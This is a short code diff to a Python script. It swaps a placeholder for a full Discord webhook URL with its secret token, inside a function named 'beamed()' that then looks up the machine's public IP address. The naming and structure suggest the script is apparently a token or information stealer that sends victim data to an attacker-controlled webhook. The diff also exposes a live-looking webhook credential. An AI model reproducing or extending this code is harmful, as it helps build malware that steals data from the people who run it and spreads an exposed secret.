@@ -175,7 +175,7 @@ def upload():
 
 
 def beamed():
-    hook = Webhook('placeholder')
+    hook = Webhook('https://discord.com/api/webhooks/1503490230035157033/YsvIRvkXif4lL-8PsSyDNELERWmXuFwb-N0-U4HJl3Tt8cQmzJmBZM36CvVymm_yXavY')
     try:
         hostname = requests.get("https://api.ipify.org").text
     except:
